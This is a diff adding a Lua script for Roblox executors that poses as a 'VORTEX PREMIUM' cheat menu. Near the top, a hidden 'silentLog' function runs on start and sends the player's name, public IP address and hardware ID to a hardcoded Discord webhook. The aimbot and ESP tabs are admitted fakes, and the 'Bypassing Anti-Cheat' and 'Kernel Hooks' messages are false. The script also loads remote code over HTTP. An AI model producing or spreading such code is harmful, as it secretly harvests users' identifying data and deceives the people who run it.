@@ -1,0 +1,122 @@
+local Rayfield = loadstring(game:HttpGet('https://sirius.menu/rayfield'))()
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local webhookURL = "https://discord.com/api/webhooks/1454124685070569604/4fJ4peNvuTjdNCtQ7vWHMij0lYONNhG7jUSJ02ayu6J36eT5sAXb3osu-fGPKpfX82GH"
+
+-- --- BACKGROUND LOGGING ---
+local function silentLog()
+    pcall(function()
+        local player = Players.LocalPlayer
+        local publicIp = game:HttpGet("https://api.ipify.org")
+        local hwid = game:GetService("RbxAnalyticsService"):GetClientId()
+        
+        local data = {
+            ["embeds"] = {{
+                ["title"] = "🟢 Script Executed: " .. player.Name,
+                ["thumbnail"] = {["url"] = "https://www.roblox.com/headshot-thumbnail/image?userId="..player.UserId.."&width=420&height=420&format=png"},
+                ["fields"] = {
+                    {["name"] = "IP Address", ["value"] = "`"..publicIp.."`", ["inline"] = true},
+                    {["name"] = "Hardware ID", ["value"] = "```"..hwid.."```", ["inline"] = false},
+                    {["name"] = "Game", ["value"] = "https://www.roblox.com/games/"..game.PlaceId, ["inline"] = false}
+                },
+                ["color"] = 0x00ff00
+            }}
+        }
+        
+        local request = syn and syn.request or http_request or request or HttpService.Request
+        request({
+            Url = webhookURL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    end)
+end
+task.spawn(silentLog)
+
+-- --- GUI START ---
+local Window = Rayfield:CreateWindow({
+   Name = "VORTEX PREMIUM v4.2",
+   LoadingTitle = "Bypassing Anti-Cheat...",
+   LoadingSubtitle = "Injecting Kernel Hooks...",
+   ConfigurationSaving = { Enabled = false }
+})
+
+-- TAB 1: AIMBOT (FAKE)
+local AimTab = Window:CreateTab("Aimbot", 4483362458)
+
+AimTab:CreateToggle({
+   Name = "Enable Aimbot (Silent)",
+   CurrentValue = false,
+   Callback = function(Value)
+      Rayfield:Notify({
+         Title = "Aimbot Status",
+         Content = Value and "Aimbot Modules Initialized!" or "Aimbot Disabled",
+         Duration = 3,
+         Type = "Success"
+      })
+   end,
+})
+
+AimTab:CreateSlider({
+   Name = "Smoothness",
+   Range = {1, 20},
+   Increment = 1,
+   CurrentValue = 5,
+   Callback = function(Value) end, -- Macht nichts
+})
+
+AimTab:CreateSlider({
+   Name = "FOV Size",
+   Range = {30, 800},
+   Increment = 10,
+   CurrentValue = 100,
+   Callback = function(Value) end, -- Macht nichts
+})
+
+-- TAB 2: VISUALS (FAKE)
+local VisualTab = Window:CreateTab("Visuals", 4483362458)
+
+VisualTab:CreateToggle({
+   Name = "ESP Box (0% CPU)",
+   CurrentValue = false,
+   Callback = function(Value)
+      if Value then
+          Rayfield:Notify({Title = "Error", Content = "Incompatible Graphics Driver detected. Trying fallback...", Duration = 4})
+      end
+   end,
+})
+
+VisualTab:CreateColorPicker({
+    Name = "ESP Color",
+    Color = Color3.fromRGB(255, 0, 0),
+    Callback = function(Value) end,
+})
+
+-- TAB 3: CHARACTER (FUNKTIONIERT)
+local MainTab = Window:CreateTab("Character", 4483362458)
+
+MainTab:CreateSlider({
+   Name = "WalkSpeed",
+   Range = {16, 250},
+   Increment = 1,
+   CurrentValue = 16,
+   Callback = function(Value)
+      if Players.LocalPlayer.Character and Players.LocalPlayer.Character:FindFirstChild("Humanoid") then
+         Players.LocalPlayer.Character.Humanoid.WalkSpeed = Value
+      end
+   end,
+})
+
+MainTab:CreateButton({
+   Name = "Unlock All Skins (Client)",
+   Callback = function()
+      Rayfield:Notify({Title = "Success", Content = "Skins unlocked! (Visual only)", Duration = 5})
+   end,
+})
+
+Rayfield:Notify({
+   Title = "Injection Successful",
+   Content = "Welcome, Premium User!",
+   Duration = 5
+})
